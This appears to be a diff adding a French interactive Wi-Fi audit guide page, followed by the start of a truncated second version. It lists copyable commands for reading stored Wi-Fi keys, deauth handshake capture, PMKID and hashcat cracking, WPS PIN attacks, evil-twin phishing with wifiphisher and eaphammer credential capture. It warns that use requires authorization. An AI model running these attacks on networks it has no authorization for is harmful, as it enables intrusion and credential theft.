@@ -1,0 +1,1537 @@
+
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Guide Interactif d'Audit Wi-Fi (2026)</title>
+  <style>
+    :root {
+      --bg: #0f172a;
+      --panel: #1e293b;
+      --panel-light: #273549;
+      --accent: #0e7c86;
+      --accent-hover: #1496a3;
+      --text: #f1f5f9;
+      --muted: #94a3b8;
+      --border: #334155;
+      --warn-bg: #3b2f13;
+      --warn-border: #d97706;
+      --ok: #10b981;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.5;
+    }
+    header {
+      background: #0b1220;
+      border-bottom: 1px solid var(--border);
+      padding: 1rem 1.5rem;
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 1rem;
+    }
+    header h1 { margin: 0; font-size: 1.25rem; color: #38bdf8; }
+    header span { font-size: 0.85rem; color: var(--muted); }
+    nav {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 0.5rem;
+      background: var(--panel);
+      padding: 0.75rem 1.5rem;
+      border-bottom: 1px solid var(--border);
+    }
+    nav button {
+      background: transparent;
+      color: var(--muted);
+      border: 1px solid var(--border);
+      padding: 0.5rem 1rem;
+      border-radius: 6px;
+      cursor: pointer;
+      font-weight: 600;
+      transition: 0.15s;
+    }
+    nav button.active, nav button:hover {
+      background: var(--accent);
+      color: #fff;
+      border-color: var(--accent);
+    }
+    main { max-width: 1100px; margin: 1.5rem auto; padding: 0 1.25rem 3rem; }
+    .warning {
+      background: var(--warn-bg);
+      border-left: 4px solid var(--warn-border);
+      padding: 0.75rem 1rem;
+      border-radius: 6px;
+      font-size: 0.9rem;
+      margin-bottom: 1.5rem;
+    }
+    .tab { display: none; }
+    .tab.active { display: block; }
+    .card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 1.25rem;
+      margin-bottom: 1rem;
+    }
+    .card h2, .card h3 { margin-top: 0; color: #38bdf8; }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(290px, 1fr));
+      gap: 1rem;
+    }
+    .cmd-box {
+      position: relative;
+      background: #0b1220;
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      padding: 0.75rem 4.5rem 0.75rem 0.85rem;
+      font-family: Consolas, Monaco, monospace;
+      font-size: 0.85rem;
+      overflow-x: auto;
+      white-space: pre-wrap;
+      margin: 0.5rem 0;
+    }
+    .copy-btn {
+      position: absolute;
+      top: 0.45rem;
+      right: 0.45rem;
+      background: var(--accent);
+      color: #fff;
+      border: none;
+      border-radius: 4px;
+      padding: 0.25rem 0.55rem;
+      font-size: 0.75rem;
+      cursor: pointer;
+    }
+    .copy-btn:hover { background: var(--accent-hover); }
+    .btn {
+      background: var(--accent);
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      padding: 0.55rem 1rem;
+      cursor: pointer;
+      font-weight: 600;
+      margin: 0.25rem 0.25rem 0.25rem 0;
+    }
+    .btn:hover { background: var(--accent-hover); }
+    .btn-secondary {
+      background: var(--panel-light);
+      border: 1px solid var(--border);
+    }
+    input, select, textarea {
+      width: 100%;
+      background: #0b1220;
+      color: var(--text);
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      padding: 0.6rem 0.75rem;
+      font-size: 0.9rem;
+      margin-top: 0.3rem;
+      margin-bottom: 0.85rem;
+    }
+    label { font-size: 0.85rem; color: var(--muted); font-weight: 600; }
+    .badge {
+      display: inline-block;
+      padding: 0.15rem 0.5rem;
+      border-radius: 999px;
+      font-size: 0.75rem;
+      font-weight: 700;
+      background: var(--accent);
+      color: #fff;
+      margin-bottom: 0.5rem;
+    }
+    table { width: 100%; border-collapse: collapse; margin-top: 0.5rem; font-size: 0.9rem; }
+    th, td {
+      border-bottom: 1px solid var(--border);
+      padding: 0.6rem 0.5rem;
+      text-align: left;
+      vertical-align: top;
+    }
+    th { color: #38bdf8; }
+    .method-list { display: flex; flex-wrap: wrap; gap: 0.4rem; margin-bottom: 1rem; }
+    .method-pill {
+      background: var(--panel-light);
+      color: var(--text);
+      border: 1px solid var(--border);
+      padding: 0.4rem 0.75rem;
+      border-radius: 6px;
+      cursor: pointer;
+      font-size: 0.85rem;
+    }
+    .method-pill.active { background: var(--accent); border-color: var(--accent); }
+  </style>
+</head>
+<body>
+  <header>
+    <div>
+      <h1>Guide Interactif d'Audit Wi-Fi</h1>
+      <span>Basé sur le Guide Pratique — Édition Décembre 2026</span>
+    </div>
+    <span style="color:#10b981;font-weight:600;">● Mode Guide (Local)</span>
+  </header>
+
+  <nav>
+    <button class="active" onclick="openTab('decision', this)">1. Arbre de décision</button>
+    <button onclick="openTab('methods', this)">2. Méthodes (0 à 8)</button>
+    <button onclick="openTab('trouble', this)">3. Dépannage</button>
+    <button onclick="openTab('report', this)">4. Fiche de rapport</button>
+  </nav>
+
+  <main>
+    <div class="warning">
+      <strong>Usage autorisé uniquement :</strong> N'appliquez ces techniques que sur des réseaux que vous possédez ou pour lesquels vous disposez d'une autorisation écrite (périmètre, cibles, fenêtre de test).
+    </div>
+
+    <!-- ONGLET 1 : ARBRE DE DECISION -->
+    <section id="decision" class="tab active">
+      <div class="card">
+        <h2>Quel chemin choisir ? (Arbre de décision)</h2>
+        <p style="color:var(--muted);">Réponds aux questions ci-dessous pour identifier la méthode adaptée à ta cible.</p>
+
+        <label>1. Le mot de passe (PSK) est-il déjà enregistré sur une machine à portée ?</label>
+        <select id="q_local" onchange="updateDecision()">
+          <option value="no">Non</option>
+          <option value="yes">Oui (Windows, Linux, macOS ou Android rooté)</option>
+        </select>
+
+        <div id="q_auth_block">
+          <label>2. Que dit la colonne AUTH de <code>airodump-ng</code> ?</label>
+          <select id="q_auth" onchange="updateDecision()">
+            <option value="wpa2">WPA2 (PSK) ou mode mixte WPA2/WPA3</option>
+            <option value="wpa3">WPA3-only (SAE)</option>
+            <option value="mgt">WPA2-Enterprise (MGT / 802.1X)</option>
+            <option value="wep">WEP (héritage)</option>
+          </select>
+        </div>
+
+        <div id="q_wpa2_block">
+          <label>3. Y a-t-il un client associé (liste STATION) ou WPS actif ?</label>
+          <select id="q_wpa2_state" onchange="updateDecision()">
+            <option value="client">Un client est associé</option>
+            <option value="noclient">Aucun client associé</option>
+            <option value="wps">WPS visible et non verrouillé (wash)</option>
+            <option value="fail">Le crack hors-ligne a échoué</option>
+          </select>
+        </div>
+
+        <div id="q_wpa3_block" style="display:none;">
+          <label>3. Le routeur est-il un modèle MediaTek à RNG faible (SAEnguine) ?</label>
+          <select id="q_wpa3_state" onchange="updateDecision()">
+            <option value="no">Non / routeur sain</option>
+            <option value="yes">Oui (modes hashcat 49800 / 51200)</option>
+          </select>
+        </div>
+      </div>
+
+      <div id="decision_result" class="card"></div>
+    </section>
+
+    <!-- ONGLET 2 : METHODES -->
+    <section id="methods" class="tab">
+      <div class="method-list" id="method_pills"></div>
+      <div class="card" id="method_detail"></div>
+    </section>
+
+    <!-- ONGLET 3 : DEPANNAGE -->
+    <section id="trouble" class="tab">
+      <div class="card">
+        <h2>Diagnostic &amp; Dépannage rapide</h2>
+        <input type="text" id="trouble_search" placeholder="Tape un symptôme (ex: busy, handshake, WPS, rockyou, gpu)..." oninput="renderTrouble()" />
+        <table>
+          <thead>
+            <tr>
+              <th>Symptôme</th>
+              <th>Cause probable</th>
+              <th>Correction</th>
+            </tr>
+          </thead>
+          <tbody id="trouble_body"></tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- ONGLET 4 : RAPPORT -->
+    <section id="report" class="tab">
+      <div class="card">
+        <h2>Générateur de fiche de rapport</h2>
+        <div class="grid">
+          <div>
+            <label>Cible (SSID, BSSID, canal, mode)</label>
+            <input id="r_target" placeholder='Ex: "MonWiFi", 74:83:C2:87:7F:98, CH 1, WPA2-PSK' />
+            <label>Méthode et prérequis</label>
+            <input id="r_method" placeholder="Ex: Handshake + deauth, client associé, clé AR9271" />
+            <label>Preuves (fichiers .cap, .hc22000, horodatage)</label>
+            <input id="r_proof" placeholder="Ex: ~/wifi-audit-out/hs.cap, hs.hc22000" />
+          </div>
+          <div>
+            <label>Résultat</label>
+            <input id="r_result" placeholder="Ex: PSK retrouvé en 12 s / Non retrouvé" />
+            <label>Limites (wordlist, débit GPU, masques)</label>
+            <input id="r_limits" placeholder="Ex: rockyou.txt + best64.rule, 1.8 MH/s" />
+            <label>Recommandations</label>
+            <input id="r_reco" value="WPA3-only + PMF, désactiver WPS, phrase de passe ≥ 16 caractères aléatoires." />
+          </div>
+        </div>
+        <button class="btn" onclick="generateReport()">Générer la fiche Markdown</button>
+        <div id="report_out_wrap" style="display:none; margin-top:1rem;">
+          <div class="cmd-box" id="report_out"></div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <script>
+    const METHODS = [
+      {
+        id: 0,
+        title: "Méthode 0 — Profil déjà enregistré",
+        badge: "Silencieux • < 1 min",
+        principle: "Lire le PSK en clair directement sur une machine déjà connectée au réseau (Windows, Linux, macOS ou Android rooté).",
+        prereq: "Accès local à un poste déjà connecté (droits administrateur/sudo selon l'OS).",
+        commands: [
+          'netsh wlan show profiles\nnetsh wlan show profile name="SSID" key=clear',
+          'nmcli -s -g 802-11-wireless-security.psk connection show "SSID"',
+          'security find-generic-password -D "AirPort network password" -a "SSID" -w'
+        ],
+        limits: "Ne révèle que les réseaux déjà mémorisés sur la machine. Inutile pour WPA2-Enterprise (pas de PSK stocké)."
+      },
+      {
+        id: 1,
+        title: "Méthode 1 — Handshake WPA/WPA2 + déauth",
+        badge: "Actif • Fiabilité haute",
+        principle: "Capturer les messages M1+M2 du 4-way handshake en forçant la reconnexion d'un client associé, puis casser le hash hors-ligne.",
+        prereq: "Clé USB compatible monitor + injection, un client associé (liste STATION), pas de PMF bloquant.",
+        commands: [
+          "sudo airmon-ng check kill && sudo airmon-ng start wlan0",
+          "sudo airodump-ng --bssid <BSSID> -c <CANAL> -w capture wlan0mon",
+          "sudo aireplay-ng --deauth 5 -a <BSSID> -c <MAC_CLIENT> wlan0mon",
+          "hcxpcapngtool -o hash.hc22000 capture-01.cap",
+          "hashcat -m 22000 -a 0 hash.hc22000 /usr/share/wordlists/rockyou.txt"
+        ],
+        limits: "Échoue sans client connecté, sur un mauvais canal ou si PMF (802.11w) est actif."
+      },
+      {
+        id: 2,
+        title: "Méthode 2 — PMKID sans client",
+        badge: "Actif • 30 s à 2 min",
+        principle: "Solliciter directement l'AP avec hcxdumptool pour obtenir un PMKID calculé à partir du PMK, sans aucune victime connectée.",
+        prereq: "Interface de base (wlan0, PAS wlan0mon), NetworkManager arrêté, AP qui renvoie le PMKID.",
+        commands: [
+          "sudo airmon-ng stop wlan0mon 2>/dev/null\nsudo systemctl stop NetworkManager wpa_supplicant\nsudo ip link set wlan0 up",
+          "sudo hcxdumptool -i wlan0 -o pmkid.pcapng --enable_status=3 --filterlist_ap=<BSSID> --filtermode=2",
+          "hcxpcapngtool -o pmkid.hc22000 -E essids.txt pmkid.pcapng",
+          "hashcat -m 22000 pmkid.hc22000 /usr/share/wordlists/rockyou.txt"
+        ],
+        limits: "Tous les routeurs ne renvoient pas de PMKID. Déconseillé en VM (latence USB) ; ne s'applique pas à WPA3-only."
+      },
+      {
+        id: 3,
+        title: "Méthode 3 — Stratégies de crack hors-ligne",
+        badge: "GPU • Hors-ligne",
+        principle: "Optimiser la recherche du PSK à partir d'un hash .hc22000 : règles de mutation, masques ciblés, attaques hybrides et sessions.",
+        prereq: "Un fichier .hc22000 valide et hashcat configuré (GPU recommandé).",
+        commands: [
+          "hashcat -m 22000 hash.hc22000 rockyou.txt -r /usr/share/hashcat/rules/best64.rule",
+          "hashcat -m 22000 hash.hc22000 -a 3 ?d?d?d?d?d?d?d?d",
+          "hashcat -m 22000 hash.hc22000 -a 6 mots.txt ?d?d?d?d",
+          "hashcat -m 22000 hash.hc22000 --show"
+        ],
+        limits: "Les phrases de passe longues et aléatoires (≥ 16 caractères) restent hors de portée."
+      },
+      {
+        id: 4,
+        title: "Méthode 4 — WPS (Pixie Dust & PIN)",
+        badge: "Moyen à Bruyant",
+        principle: "Exploiter la faiblesse du PIN WPS à 8 chiffres (validé en deux moitiés) ou un générateur aléatoire prévisible (Pixie Dust).",
+        prereq: "WPS activé et non verrouillé (Lck = No dans wash).",
+        commands: [
+          "sudo wash -i wlan0mon",
+          "sudo reaver -i wlan0mon -b <BSSID> -c <CANAL> -vv -K 1",
+          "sudo reaver -i wlan0mon -b <BSSID> -c <CANAL> -vv -d 2"
+        ],
+        limits: "Désactivé par défaut sur la plupart des box récentes ; WPS 2.0 verrouille après quelques échecs."
+      },
+      {
+        id: 5,
+        title: "Méthode 5 — Evil Twin et portail captif",
+        badge: "Très bruyant • Ingénierie sociale",
+        principle: "Créer un faux point d'accès avec le même SSID et une page de portail captif incitant un client à saisir le mot de passe Wi-Fi.",
+        prereq: "Autorisation explicite de phishing, idéalement 2 interfaces Wi-Fi (AP + monitor).",
+        commands: [
+          'sudo wifiphisher -e "<SSID>" -p firmware-upgrade -nJ',
+          "sudo airgeddon"
+        ],
+        limits: "Les OS récents détectent les portails captifs et PMF bloque la déauthentification."
+      },
+      {
+        id: 6,
+        title: "Méthode 6 — WPA2-Enterprise (802.1X)",
+        badge: "Bruyant • Entreprise",
+        principle: "Déployer un faux AP 802.1X pour capturer l'identité et un challenge/réponse MSCHAPv2 si le client ne valide pas le certificat serveur.",
+        prereq: "Réseau MGT sans validation stricte du certificat CA ou sans EAP-TLS.",
+        commands: [
+          'sudo ./eaphammer -i wlan0 --channel 1 --auth wpa-eap --essid "Corp-Corp" --creds',
+          "hashcat -m 5500 creds.hc5500 /usr/share/wordlists/rockyou.txt"
+        ],
+        limits: "Inopérant face à EAP-TLS et aux clients modernes qui rejettent les certificats auto-signés."
+      },
+      {
+        id: 7,
+        title: "Méthode 7 — WPA3 / SAE",
+        badge: "Très difficile • Rare",
+        principle: "WPA3-SAE (Dragonfly) empêche le crack hors-ligne sur un routeur sain. On teste le mode transition WPA2 ou la faille SAEnguine (MediaTek).",
+        prereq: "Mode transition WPA2/WPA3 actif, ou routeur MediaTek à RNG 32 bits faible (hashcat > 8.1.0).",
+        commands: [
+          "hashcat -m 49800 sae01.hash rockyou.txt",
+          "hashcat -m 51200 sae02.hash rockyou.txt"
+        ],
+        limits: "Un réseau WPA3-only à jour doit être rapporté comme résistant."
+      },
+      {
+        id: 8,
+        title: "Méthode 8 — WEP & attaques périphériques",
+        badge: "Héritage / Audit config",
+        principle: "Exploiter les collisions d'IV WEP (PTW), contourner un filtrage MAC ou vérifier l'interface d'administration du routeur.",
+        prereq: "Réseau WEP ou accès au réseau local pour tester la page d'admin.",
+        commands: [
+          "sudo aireplay-ng --fakeauth 0 -e LABO_WEP -a <BSSID> -h <MAC> wlan0mon",
+          "sudo aireplay-ng --arpreplay -b <BSSID> -h <MAC> wlan0mon",
+          "sudo aircrack-ng -b <BSSID> labo.cap",
+          "nmap -p 80,443,8080,8443 192.168.1.1"
+        ],
+        limits: "Un réseau WEP en 2026 est une anomalie critique à signaler immédiatement."
+      }
+    ];
+
+    const TROUBLE = [
+      ["airmon-ng start n'active rien", "Pilote sans monitor / mauvaise interface", "Utiliser une clé USB compatible ; sinon iw dev wlan0 set type monitor"],
+      ["Device or resource busy", "NetworkManager / wpa_supplicant actifs", "sudo airmon-ng check kill ou arrêter les services"],
+      ["Aucun handshake capturé", "Mauvais canal, pas de client, PMF, portée", "Verrouiller -c + --bssid, vérifier STATION, se rapprocher"],
+      ["No valid WPA handshakes found", "M1/M2 incomplets", "Relancer la capture ; vérifier avec hcxpcapngtool"],
+      ["hashcat : no devices", "Pilote GPU / OpenCL absent", "Installer nvidia-opencl ou mesa-opencl-icd"],
+      ["Separator / Signature unmatched", "Mauvais format ou mode hashcat", "Fichier issu de hcxpcapngtool, mode 22000"],
+      ["Exhausted très vite", "Wordlist trop courte / mauvais hash", "Essayer règles, hybride, vérifier ESSID"],
+      ["Cracked mais --show vide", "Potfile différent", "Utiliser --potfile-path et la même session"],
+      ["hcxdumptool : interface occupée", "wlan0mon ou NetworkManager actif", "Arrêter wlan0mon, utiliser wlan0 ; éviter les VM"],
+      ["reaver : WPS locked / lenteur", "WPS 2.0, lockout", "Abandonner le PIN ; tenter Pixie seulement si frais"],
+      ["Permission denied", "Mode monitor exige root", "Relancer avec sudo"],
+      ["rockyou introuvable", "Archive non décompressée", "sudo gunzip /usr/share/wordlists/rockyou.txt.gz"]
+    ];
+
+    function openTab(id, btn) {
+      document.querySelectorAll(".tab").forEach(t => t.classList.remove("active"));
+      document.querySelectorAll("nav button").forEach(b => b.classList.remove("active"));
+      document.getElementById(id).classList.add("active");
+      if (btn) btn.classList.add("active");
+    }
+
+    function copyText(text, btn) {
+      navigator.clipboard.writeText(text).then(() => {
+        const old = btn.textContent;
+        btn.textContent = "Copié !";
+        setTimeout(() => (btn.textContent = old), 1200);
+      });
+    }
+
+    function makeCmdBox(cmd) {
+      const wrap = document.createElement("div");
+      wrap.className = "cmd-box";
+      wrap.textContent = cmd;
+      const btn = document.createElement("button");
+      btn.className = "copy-btn";
+      btn.textContent = "Copier";
+      btn.onclick = () => copyText(cmd, btn);
+      wrap.appendChild(btn);
+      return wrap;
+    }
+
+    function renderMethods(selectedId = 0) {
+      const pills = document.getElementById("method_pills");
+      pills.innerHTML = "";
+      METHODS.forEach(m => {
+        const b = document.createElement("button");
+        b.className = "method-pill" + (m.id === selectedId ? " active" : "");
+        b.textContent = "M" + m.id + " — " + m.title.split("—")[1].trim();
+        b.onclick = () => renderMethods(m.id);
+        pills.appendChild(b);
+      });
+
+      const m = METHODS.find(x => x.id === selectedId);
+      const detail = document.getElementById("method_detail");
+      detail.innerHTML = `
+        <span class="badge">${m.badge}</span>
+        <h2>${m.title}</h2>
+        <p><strong>Principe :</strong> ${m.principle}</p>
+        <p><strong>Prérequis :</strong> ${m.prereq}</p>
+        <h3>Commandes clés</h3>
+        <div id="m_cmds"></div>
+        <p style="margin-top:1rem;"><strong>Limites :</strong> ${m.limits}</p>
+      `;
+      const cmdsWrap = document.getElementById("m_cmds");
+      m.commands.forEach(c => cmdsWrap.appendChild(makeCmdBox(c)));
+    }
+
+    function updateDecision() {
+      const local = document.getElementById("q_local").value;
+      const auth = document.getElementById("q_auth").value;
+      document.getElementById("q_auth_block").style.display = local === "no" ? "block" : "none";
+      document.getElementById("q_wpa2_block").style.display = (local === "no" && auth === "wpa2") ? "block" : "none";
+      document.getElementById("q_wpa3_block").style.display = (local === "no" && auth === "wpa3") ? "block" : "none";
+
+      let recId = 0, text = "";
+      if (local === "yes") {
+        recId = 0;
+        text = "Utilise la <strong>Méthode 0</strong> pour lire le mot de passe directement depuis le profil local.";
+      } else if (auth === "wep") {
+        recId = 8;
+        text = "Réseau obsolète : applique la <strong>Méthode 8 (WEP / PTW)</strong>.";
+      } else if (auth === "mgt") {
+        recId = 6;
+        text = "Réseau d'entreprise 802.1X : oriente-toi vers la <strong>Méthode 6 (eaphammer / MSCHAPv2)</strong>.";
+      } else if (auth === "wpa3") {
+        const w3 = document.getElementById("q_wpa3_state").value;
+        if (w3 === "yes") {
+          recId = 7;
+          text = "Routeur MediaTek à RNG faible : utilise la <strong>Méthode 7 (hashcat 49800 / 51200)</strong>.";
+        } else {
+          recId = 5;
+          text = "Pas de crack hors-ligne sur un routeur WPA3 sain. Pistes restantes : <strong>portail captif (Méthode 5)</strong> si autorisé, ou audit de l'interface d'admin.";
+        }
+      } else {
+        const st = document.getElementById("q_wpa2_state").value;
+        if (st === "client") {
+          recId = 1;
+          text = "Client présent : lance la <strong>Méthode 1 (Handshake + déauth)</strong> puis crack avec hashcat.";
+        } else if (st === "noclient") {
+          recId = 2;
+          text = "Aucun client associé : tente la <strong>Méthode 2 (PMKID)</strong> sans client.";
+        } else if (st === "wps") {
+          recId = 4;
+          text = "WPS actif : tente la <strong>Méthode 4 (Pixie Dust d'abord, puis PIN)</strong>.";
+        } else {
+          recId = 5;
+          text = "Si le crack hors-ligne a échoué, envisage la <strong>Méthode 5 (Evil Twin)</strong> uniquement si le test de phishing est autorisé.";
+        }
+      }
+
+      document.getElementById("decision_result").innerHTML = `
+        <h3>Recommandation</h3>
+        <p>${text}</p>
+        <button class="btn" onclick="goToMethod(${recId})">Ouvrir la fiche Méthode ${recId}</button>
+      `;
+    }
+
+    function goToMethod(id) {
+      const btn = document.querySelectorAll("nav button")[1];
+      openTab("methods", btn);
+      renderMethods(id);
+    }
+
+    function renderTrouble() {
+      const q = document.getElementById("trouble_search").value.toLowerCase();
+      const body = document.getElementById("trouble_body");
+      body.innerHTML = "";
+      TROUBLE.filter(row => row.join(" ").toLowerCase().includes(q)).forEach(row => {
+        const tr = document.createElement("tr");
+        tr.innerHTML = `<td><strong>${row[0]}</strong></td><td>${row[1]}</td><td>${row[2]}</td>`;
+        body.appendChild(tr);
+      });
+    }
+
+    function generateReport() {
+      const md = [
+        "## Fiche de rapport — Audit Wi-Fi",
+        `- **Cible :** ${document.getElementById("r_target").value || "N/A"}`,
+        `- **Méthode et prérequis :** ${document.getElementById("r_method").value || "N/A"}`,
+        `- **Preuves :** ${document.getElementById("r_proof").value || "N/A"}`,
+        `- **Résultat :** ${document.getElementById("r_result").value || "N/A"}`,
+        `- **Limites :** ${document.getElementById("r_limits").value || "N/A"}`,
+        `- **Recommandations :** ${document.getElementById("r_reco").value || "N/A"}`
+      ].join("\n");
+      const wrap = document.getElementById("report_out_wrap");
+      const out = document.getElementById("report_out");
+      wrap.style.display = "block";
+      out.innerHTML = "";
+      out.appendChild(makeCmdBox(md));
+    }
+
+    renderMethods(0);
+    updateDecision();
+    renderTrouble();
+  </script>
+</body>
+</html>
+
+
+
+
+Traité et analysé dans le code
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Guide Interactif d'Audit Wi-Fi v2 — Parcours Conditionnel</title>
+  <style>
+    :root {
+      --bg: #0f172a;
+      --panel: #1e293b;
+      --panel-light: #273549;
+      --accent: #0e7c86;
+      --accent-hover: #1496a3;
+      --text: #f1f5f9;
+      --muted: #94a3b8;
+      --border: #334155;
+      --warn-bg: #3b2f13;
+      --warn-border: #d97706;
+      --ok: #10b981;
+      --ok-bg: rgba(16, 185, 129, 0.12);
+      --danger: #ef4444;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.5;
+    }
+    header {
+      background: #0b1220;
+      border-bottom: 1px solid var(--border);
+      padding: 1rem 1.5rem;
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 1rem;
+    }
+    header h1 { margin: 0; font-size: 1.25rem; color: #38bdf8; }
+    header span { font-size: 0.85rem; color: var(--muted); }
+    nav {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 0.5rem;
+      background: var(--panel);
+      padding: 0.75rem 1.5rem;
+      border-bottom: 1px solid var(--border);
+    }
+    nav button {
+      background: transparent;
+      color: var(--muted);
+      border: 1px solid var(--border);
+      padding: 0.5rem 1rem;
+      border-radius: 6px;
+      cursor: pointer;
+      font-weight: 600;
+      transition: 0.15s;
+    }
+    nav button.active, nav button:hover {
+      background: var(--accent);
+      color: #fff;
+      border-color: var(--accent);
+    }
+    main { max-width: 1100px; margin: 1.5rem auto; padding: 0 1.25rem 3rem; }
+    .warning {
+      background: var(--warn-bg);
+      border-left: 4px solid var(--warn-border);
+      padding: 0.75rem 1rem;
+      border-radius: 6px;
+      font-size: 0.9rem;
+      margin-bottom: 1.25rem;
+    }
+    .tab { display: none; }
+    .tab.active { display: block; }
+    .card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 1.25rem;
+      margin-bottom: 1rem;
+    }
+    .card h2, .card h3 { margin-top: 0; color: #38bdf8; }
+    .step-card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-left: 4px solid var(--accent);
+      border-radius: 8px;
+      padding: 1.15rem 1.25rem;
+      margin-bottom: 1rem;
+      transition: opacity 0.2s, border-color 0.2s;
+    }
+    .step-card.locked {
+      opacity: 0.45;
+      pointer-events: none;
+      border-left-color: var(--border);
+    }
+    .step-card.done {
+      border-left-color: var(--ok);
+      background: linear-gradient(90deg, var(--ok-bg), var(--panel) 40%);
+    }
+    .step-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 0.75rem;
+      margin-bottom: 0.5rem;
+    }
+    .step-title { font-size: 1.05rem; font-weight: 700; color: #38bdf8; }
+    .step-card.done .step-title { color: var(--ok); }
+    .step-status {
+      font-size: 0.75rem;
+      font-weight: 700;
+      padding: 0.15rem 0.55rem;
+      border-radius: 999px;
+      background: var(--panel-light);
+      color: var(--muted);
+    }
+    .step-card.done .step-status { background: var(--ok); color: #0b1220; }
+    .check-row {
+      display: flex;
+      align-items: flex-start;
+      gap: 0.6rem;
+      padding: 0.5rem 0.65rem;
+      background: #0b1220;
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      margin-top: 0.55rem;
+      cursor: pointer;
+    }
+    .check-row input[type="checkbox"] {
+      width: auto;
+      margin: 0.25rem 0 0 0;
+      transform: scale(1.2);
+      accent-color: var(--ok);
+      cursor: pointer;
+    }
+    .branch-box {
+      background: rgba(14, 124, 134, 0.1);
+      border: 1px dashed var(--accent);
+      border-radius: 6px;
+      padding: 0.85rem 1rem;
+      margin-top: 0.75rem;
+    }
+    .alert-box {
+      background: var(--warn-bg);
+      border-left: 3px solid var(--warn-border);
+      border-radius: 4px;
+      padding: 0.65rem 0.85rem;
+      margin-top: 0.6rem;
+      font-size: 0.88rem;
+    }
+    .progress-wrap {
+      background: #0b1220;
+      border: 1px solid var(--border);
+      border-radius: 999px;
+      height: 12px;
+      overflow: hidden;
+      margin: 0.5rem 0 0.25rem;
+    }
+    .progress-bar {
+      height: 100%;
+      width: 0%;
+      background: linear-gradient(90deg, var(--accent), var(--ok));
+      transition: width 0.25s;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(290px, 1fr));
+      gap: 1rem;
+    }
+    .cmd-box {
+      position: relative;
+      background: #0b1220;
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      padding: 0.65rem 4.5rem 0.65rem 0.85rem;
+      font-family: Consolas, Monaco, monospace;
+      font-size: 0.84rem;
+      overflow-x: auto;
+      white-space: pre-wrap;
+      margin: 0.45rem 0;
+    }
+    .copy-btn {
+      position: absolute;
+      top: 0.4rem;
+      right: 0.4rem;
+      background: var(--accent);
+      color: #fff;
+      border: none;
+      border-radius: 4px;
+      padding: 0.22rem 0.5rem;
+      font-size: 0.75rem;
+      cursor: pointer;
+    }
+    .copy-btn:hover { background: var(--accent-hover); }
+    .btn {
+      background: var(--accent);
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      padding: 0.55rem 1rem;
+      cursor: pointer;
+      font-weight: 600;
+      margin: 0.25rem 0.35rem 0.25rem 0;
+    }
+    .btn:hover { background: var(--accent-hover); }
+    .btn-secondary {
+      background: var(--panel-light);
+      border: 1px solid var(--border);
+    }
+    input, select, textarea {
+      width: 100%;
+      background: #0b1220;
+      color: var(--text);
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      padding: 0.55rem 0.75rem;
+      font-size: 0.9rem;
+      margin-top: 0.3rem;
+      margin-bottom: 0.75rem;
+    }
+    label { font-size: 0.85rem; color: var(--muted); font-weight: 600; }
+    .badge {
+      display: inline-block;
+      padding: 0.15rem 0.5rem;
+      border-radius: 999px;
+      font-size: 0.75rem;
+      font-weight: 700;
+      background: var(--accent);
+      color: #fff;
+      margin-bottom: 0.5rem;
+    }
+    table { width: 100%; border-collapse: collapse; margin-top: 0.5rem; font-size: 0.9rem; }
+    th, td {
+      border-bottom: 1px solid var(--border);
+      padding: 0.6rem 0.5rem;
+      text-align: left;
+      vertical-align: top;
+    }
+    th { color: #38bdf8; }
+    .method-list { display: flex; flex-wrap: wrap; gap: 0.4rem; margin-bottom: 1rem; }
+    .method-pill {
+      background: var(--panel-light);
+      color: var(--text);
+      border: 1px solid var(--border);
+      padding: 0.4rem 0.75rem;
+      border-radius: 6px;
+      cursor: pointer;
+      font-size: 0.85rem;
+    }
+    .method-pill.active { background: var(--accent); border-color: var(--accent); }
+    .log-box {
+      background: #0b1220;
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      padding: 0.65rem 0.85rem;
+      font-size: 0.82rem;
+      color: var(--muted);
+      max-height: 150px;
+      overflow-y: auto;
+    }
+    .log-box div { padding: 0.15rem 0; border-bottom: 1px dashed #1e293b; }
+  </style>
+</head>
+<body>
+  <header>
+    <div>
+      <h1>Guide Interactif d'Audit Wi-Fi (v2)</h1>
+      <span>Parcours conditionnel : coche une étape pour débloquer l'action suivante</span>
+    </div>
+    <button class="btn btn-secondary" onclick="resetWorkflow()">Réinitialiser le parcours</button>
+  </header>
+
+  <nav>
+    <button class="active" onclick="openTab('workflow', this)">1. Parcours guidé (Checklist)</button>
+    <button onclick="openTab('methods', this)">2. Méthodes (0 à 8)</button>
+    <button onclick="openTab('trouble', this)">3. Dépannage</button>
+    <button onclick="openTab('report', this)">4. Fiche de rapport</button>
+  </nav>
+
+  <main>
+    <div class="warning">
